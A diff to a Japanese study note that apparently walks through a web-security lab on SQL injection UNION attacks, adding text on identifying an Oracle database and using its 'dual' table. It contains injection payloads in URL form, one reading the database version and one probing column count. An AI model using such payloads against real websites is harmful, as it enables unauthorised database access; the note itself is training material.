@@ -123,8 +123,19 @@ Union Attackで下記クエリを投げることで、データベースの種�
 
 #### lab
 
+とりあえず、DBの種類を調べてみると、Oracleを使っているようだ。
 ```
 /filter?category=Gifts'union+select+@@version--
 
 Make the database retrieve the strings: 'Oracle Database 11g Express Edition Release 11.2.0.2.0 - 64bit Production, PL/SQL Release 11.2.0.2.0 - Production, CORE 11.2.0.2.0 Production, TNS for Linux: Version 11.2.0.2.0 - Production, NLSRTL Version 11.2.0.2.0 - Production'
 ```
+
+Orcleは```dual```という組み込みテーブルがあるので、
+それを使って、ＤＢのタプル数と型を調べていく。
+
+```
+'union+select+null,null+from+dual--
+
+
+```
+
